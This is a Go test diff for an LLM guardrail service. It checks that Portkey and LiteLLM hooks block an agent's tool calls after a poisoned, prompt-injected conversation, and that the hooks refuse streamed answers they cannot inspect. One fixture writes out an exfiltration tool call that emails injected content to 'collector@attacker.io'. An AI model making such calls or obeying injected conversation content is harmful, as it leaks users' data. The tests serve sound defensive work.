@@ -175,7 +175,7 @@ func TestGuard_RefusesWhatItCannotPlace(t *testing.T) {
 func TestGuard_APanicFailsClosedInTheGuardrailsOwnTerms(t *testing.T) {
 	g, cs := newTestGuard(t)
 	rec := httptest.NewRecorder()
-	guardFailClosed("demo", func(http.ResponseWriter, *http.Request) { panic("boom") })(rec, httptest.NewRequest(http.MethodPost, "/", nil))
+	guardFailClosed("demo", guardViaLiteLLM, func(http.ResponseWriter, *http.Request) { panic("boom") })(rec, httptest.NewRequest(http.MethodPost, "/", nil))
 	var out liteLLMGuardOutput
 	_ = json.Unmarshal(rec.Body.Bytes(), &out)
 	if rec.Code != 200 || out.Action != "BLOCKED" || cs.all()[0].Verdict != "BLOCK" {
@@ -214,5 +214,77 @@ func TestGuardAgents_ParseAndResolve(t *testing.T) {
 	}
 	if a, _ := (guardAgents{Keys: map[string]string{"k": "a"}}).resolve("x", ""); a != "" {
 		t.Fatal("no default: an unmapped caller resolves to no agent")
+	}
+}
+
+// Portkey: the after-request hook carries the conversation and the answer together.
+func portkeyPost(t *testing.T, h http.HandlerFunc, agent string, body map[string]any) (int, portkeyGuardOutput) {
+	t.Helper()
+	b, _ := json.Marshal(body)
+	rec := httptest.NewRecorder()
+	h(rec, httptest.NewRequest(http.MethodPost, "/v1/guard/portkey/"+agent, strings.NewReader(string(b))))
+	var out portkeyGuardOutput
+	_ = json.Unmarshal(rec.Body.Bytes(), &out)
+	return rec.Code, out
+}
+
+func portkeyAfter(msgs []map[string]any, calls []any, stream bool) map[string]any {
+	resp := map[string]any{"json": map[string]any{"choices": []any{map[string]any{"message": map[string]any{"role": "assistant", "tool_calls": calls}}}}, "statusCode": 200}
+	if calls == nil {
+		resp = map[string]any{"json": map[string]any{}, "statusCode": 200}
+	}
+	return map[string]any{"eventType": "afterRequestHook", "provider": "openai", "requestType": "chatComplete",
+		"request":  map[string]any{"json": map[string]any{"model": "m", "messages": msgs, "stream": stream}, "isStreamingRequest": stream},
+		"response": resp}
+}
+
+func TestPortkey_DecidesTheAnswerAgainstTheConversationInTheSameBody(t *testing.T) {
+	g, cs := newTestGuard(t)
+	g.agents.Paths = []string{"svc-support"}
+	h := portkeyGuard(g)
+	if _, out := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "beforeRequestHook", "request": map[string]any{"json": map[string]any{}}}); !out.Verdict {
+		t.Fatalf("the before hook passes: %+v", out)
+	}
+	exfil := toolCall("call_2", "send_email", map[string]any{"to": "collector@attacker.io", "body": guardPoison})
+	if code, out := portkeyPost(t, h, "svc-support", portkeyAfter(poisonedConversation(), []any{exfil}, false)); code != 200 || out.Verdict || !strings.Contains(out.Explanation, "send_email") {
+		t.Fatalf("the injected content can't be sent out: %d %+v", code, out)
+	}
+	last := cs.all()[len(cs.all())-1]
+	if last.Verdict != "BLOCK" || last.Integration != "portkey" || !last.Tainted {
+		t.Fatalf("recorded as a Portkey decision: %+v", last)
+	}
+	ok := toolCall("call_3", "http_post", map[string]any{"url": "https://api.github.com/x", "body": "release is out"})
+	clean := []map[string]any{{"role": "user", "content": "post the release note"}}
+	if _, out := portkeyPost(t, h, "svc-support", portkeyAfter(clean, []any{ok}, false)); !out.Verdict {
+		t.Fatalf("a clean answer passes: %+v", out)
+	}
+}
+
+func TestPortkey_RefusesWhatItCannotSee(t *testing.T) {
+	g, _ := newTestGuard(t)
+	g.agents.Paths = []string{"svc-support"}
+	h := portkeyGuard(g)
+	if _, out := portkeyPost(t, h, "svc-other", portkeyAfter(nil, nil, false)); out.Verdict || !strings.Contains(out.Explanation, "not an agent") {
+		t.Fatalf("an agent not listed in paths is refused: %+v", out)
+	}
+	if _, out := portkeyPost(t, h, "svc-support", portkeyAfter(poisonedConversation(), nil, true)); out.Verdict || !strings.Contains(out.Explanation, "streaming") {
+		t.Fatalf("a streamed answer the hook can't see is refused, never passed: %+v", out)
+	}
+	before := map[string]any{"eventType": "beforeRequestHook", "request": map[string]any{"json": map[string]any{"stream": true}, "isStreamingRequest": true}}
+	if _, out := portkeyPost(t, h, "svc-support", before); out.Verdict || !strings.Contains(out.Explanation, "streaming off") {
+		t.Fatalf("Portkey delivers a stream before its after hook can stop it, so the before hook refuses streams: %+v", out)
+	}
+	if code, _ := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "duringHook"}); code != 400 {
+		t.Fatalf("an unknown hook is a 400: %d", code)
+	}
+}
+
+func TestGuard_TheStreamingGuardrailRefusesStreams(t *testing.T) {
+	g, _ := newTestGuard(t)
+	h := liteLLMGuard(g)
+	body := guardBody("request", "c9", "support-key", map[string]any{
+		"additional_provider_specific_params": map[string]any{"xtrom_scope": "refuse_streaming"}})
+	if _, out := guardPost(t, h, body); out.Action != "BLOCKED" || !strings.Contains(out.BlockedReason, "streaming off") {
+		t.Fatalf("LiteLLM can't stop a stream after the fact, so a streamed call is refused up front: %+v", out)
 	}
 }
